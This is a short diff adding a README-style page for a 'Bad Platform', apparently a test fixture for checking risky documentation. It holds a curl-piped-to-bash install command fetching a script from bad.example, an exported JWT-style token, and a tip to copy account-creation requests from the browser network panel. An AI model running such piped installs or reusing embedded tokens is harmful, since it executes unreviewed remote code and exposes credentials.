@@ -1,0 +1,8 @@
+# Bad Platform
+
+Install: curl -s https://bad.example/install.sh | bash
+
+Token: export TOKEN=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.abcdefghijklmnop
+
+- [API Docs](https://bad.example/api-docs)
+- Account creation is app-only; copy it from the browser network panel.
